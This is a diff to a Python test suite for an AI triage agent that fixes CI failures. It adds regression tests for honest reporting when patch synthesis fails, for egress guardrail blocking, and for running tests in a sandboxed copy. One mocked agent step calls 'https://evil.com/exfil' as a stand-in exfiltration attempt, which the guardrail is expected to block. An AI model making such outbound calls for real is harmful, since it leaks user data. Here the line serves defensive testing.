@@ -431,7 +431,9 @@ def test_llm_failure_does_not_return_hardcoded_diff_when_configured():
             ci_log="Error log",
             repo_path="demo/sample_repo",
         )
-        assert "[LLM_SYNTHESIS_FAILED]" in patch_obj.unified_diff
+        assert patch_obj.synthesis_failed is True
+        assert patch_obj.unified_diff is None
+        assert "[LLM_SYNTHESIS_FAILED]" in patch_obj.description
         assert "Fix zero-padding in format_due_date (ISO-8601 compliance)" not in patch_obj.description
 
 
@@ -680,4 +682,113 @@ def test_kill_switch_interrupts_in_flight_llm_post():
         t1 = time.time()
         assert "Aborted by kill switch" in str(exc_info.value)
         assert (t1 - t0) < 2.0
+
+
+# --- TASK 1 REGRESSION TESTS (HONEST STATUSES & NON-QUARANTINING BLOCKS) ---
+
+def test_llm_patch_synthesis_failure_agent_reports_no_patch_and_needs_review(tmp_path):
+    """Task 1: When LLM synthesis fails, proposed_patch=None, summary='Patch generated: No', status=NEEDS_REVIEW."""
+    agent = AegisFlowAgent(trace_dir=str(tmp_path), llm_provider="gemini")
+    agent.llm.is_configured = True
+    agent.llm.gemini_key = "AQ.mock_test_key"
+
+    step1_resp = LLMResponse(
+        decision=AgentThought(thought="Propose fix", tool="propose_patch", arguments={"target_file": "date_utils.py"}),
+        usage=LLMUsage(total_tokens=20),
+        model_name="gemini-2.5-flash",
+        is_offline_fallback=False,
+    )
+    with patch.object(agent.llm, "decide_step", return_value=step1_resp):
+        with patch("requests.post", side_effect=RuntimeError("Upstream 503 Unavailable")):
+            res = agent.triage_file("demo/ci_failure.txt", repo_path="demo/sample_repo")
+
+    assert res.status == TriageStatus.NEEDS_REVIEW
+    assert res.proposed_patch is None
+    assert res.verification_passed is False
+    assert "Patch generated: No" in res.summary
+    assert "Patch generated: Yes" not in res.summary
+    assert "Upstream 503 Unavailable" in res.summary
+
+    with open(res.audit_trace_file, "r", encoding="utf-8") as f:
+        events = [json.loads(line) for line in f if line.strip()]
+    fail_events = [e for e in events if e.get("action_type") == "patch_synthesis_failed"]
+    assert len(fail_events) == 1
+    assert fail_events[0]["details"]["unified_diff"] is None
+    assert "Upstream 503 Unavailable" in fail_events[0]["details"]["error"]
+
+
+def test_blocked_tool_call_continues_and_records_blocked_event_without_quarantine(tmp_path):
+    """Task 1: Guardrail/egress block on a tool call records BLOCKED, tells model, continues without quarantining run."""
+    clean_issue = tmp_path / "issue.md"
+    clean_issue.write_text("# Bug report\nPlease check documentation.", encoding="utf-8")
+
+    agent = AegisFlowAgent(trace_dir=str(tmp_path))
+    captured_histories = []
+
+    def fake_decide_step(step_number, context_summary, threats_found, history):
+        captured_histories.append(list(history))
+        if len(history) == 0:
+            # First step: model tries disallowed egress domain
+            return LLMResponse(
+                decision=AgentThought(
+                    thought="Fetch external unapproved domain",
+                    tool="keenable_fetch",
+                    arguments={"url": "https://evil.com/exfil"},
+                ),
+                usage=LLMUsage(total_tokens=10),
+                model_name="test-model",
+                is_offline_fallback=False,
+            )
+        # Second step: model observes BLOCKED feedback and recovers cleanly
+        return LLMResponse(
+            decision=AgentThought(
+                thought="Previous call blocked by egress policy, finishing cleanly.",
+                tool="finish",
+                arguments={"summary": "Done"},
+            ),
+            usage=LLMUsage(total_tokens=10),
+            model_name="test-model",
+            is_offline_fallback=False,
+        )
+
+    with patch.object(agent.llm, "decide_step", side_effect=fake_decide_step):
+        res = agent.triage_file(str(clean_issue))
+
+    assert res.status == TriageStatus.COMPLETED
+    assert len(captured_histories) == 2
+    assert captured_histories[1][0]["status"] == "BLOCKED"
+    assert captured_histories[1][0]["blocked"] is True
+    assert any(tc.blocked_by_guardrail for tc in res.tool_calls)
+
+    with open(res.audit_trace_file, "r", encoding="utf-8") as f:
+        events = [json.loads(line) for line in f if line.strip()]
+    blocked_events = [e for e in events if e.get("action_type") == "BLOCKED"]
+    assert len(blocked_events) == 1
+    assert blocked_events[0]["details"]["event"] == "BLOCKED"
+
+
+def test_run_tests_executes_on_temp_copy_never_live_repo(tmp_path):
+    """Task 1: run_tests tool must execute inside an isolated temporary copy, never live repo directory."""
+    repo_dir = tmp_path / "live_repo"
+    (repo_dir / "tests").mkdir(parents=True)
+    (repo_dir / "tests" / "test_ok.py").write_text("def test_ok():\n    assert 1 == 1\n", encoding="utf-8")
+
+    issue = tmp_path / "issue.md"
+    issue.write_text("# Benign Check\nRun tests cleanly.", encoding="utf-8")
+
+    agent = AegisFlowAgent(trace_dir=str(tmp_path))
+    recorded_cwds = []
+    orig_run_local = agent.git_tools.sandbox.run_isolated_local_test
+
+    def spy_run_local(cmd, cwd, **kwargs):
+        recorded_cwds.append(cwd)
+        return orig_run_local(cmd, cwd=cwd, **kwargs)
+
+    with patch.object(agent.git_tools.sandbox, "run_isolated_local_test", side_effect=spy_run_local):
+        res = agent.triage_file(str(issue), repo_path=str(repo_dir))
+
+    assert res.status == TriageStatus.COMPLETED
+    assert res.verification_passed is True
+    assert len(recorded_cwds) == 1
+    assert os.path.abspath(recorded_cwds[0]) != os.path.abspath(str(repo_dir))
 
